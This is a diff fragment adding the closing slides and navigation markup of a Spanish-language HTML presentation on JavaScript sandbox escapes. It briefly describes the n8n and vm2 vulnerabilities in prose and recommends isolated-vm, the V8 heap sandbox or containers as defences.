+            <p>Un <code>catch</code> que reintenta con otro tipo (array → <code>String()</code>) salta la sanitización: el patrón de <strong>CVE-2026-25049</strong> en n8n.</p>
+          </div>
+          <div class="card cyan reveal">
+            <div class="ico">⚙</div>
+            <h3>El motor manda</h3>
+            <p>vm2 demostró que una defensa en JS no controla a V8: <code>CreateArrayFromList</code> creó un objeto host y el proxy nunca lo vio (<strong>CVE-2023-32314</strong>).</p>
+          </div>
+        </div>
+        <div class="callout ok reveal">
+          <span class="tag">Defensa recomendada</span>
+          <span>No confíes en sandboxes de lenguaje para código no confiable: usa <strong><code>isolated-vm</code></strong>, el <strong>V8 heap sandbox</strong> o aísla el proceso con <strong>contenedores</strong>. Desconfía de cualquier librería cuyo nombre prometa seguridad.</span>
+        </div>
+      </div>
+    </section>
+
+  </main>
+
+  <!-- ================= FOOTER ================= -->
+  <footer class="footer">
+    <div class="progress" id="progress"></div>
+    <span class="label" id="sectionLabel">Presentación</span>
+    <span class="spacer"></span>
+    <span class="counter"><b id="counterNow">1</b> / <span id="counterTotal">49</span></span>
+    <div class="nav-group">
+      <button class="navbtn" id="btnToc" title="Índice (T)">☰</button>
+      <button class="navbtn" id="btnFull" title="Pantalla completa (F)">⛶</button>
+      <button class="navbtn" id="btnPrev" title="Anterior (←)">‹</button>
+      <button class="navbtn primary" id="btnNext" title="Siguiente (→)">›</button>
+    </div>
+  </footer>
+</div>
+
+<!-- ================= ÍNDICE / DRAWER ================= -->
+<div class="scrim" id="scrim"></div>
+<nav class="drawer" id="drawer" aria-label="Índice de diapositivas">
+  <div class="drawer-head">
+    <h3>Índice</h3>
+    <button class="close" id="btnCloseToc">✕</button>
+  </div>
+  <div id="tocBody"></div>
+</nav>
+
+<script src="app.js"></script>
+</body>
+</html>
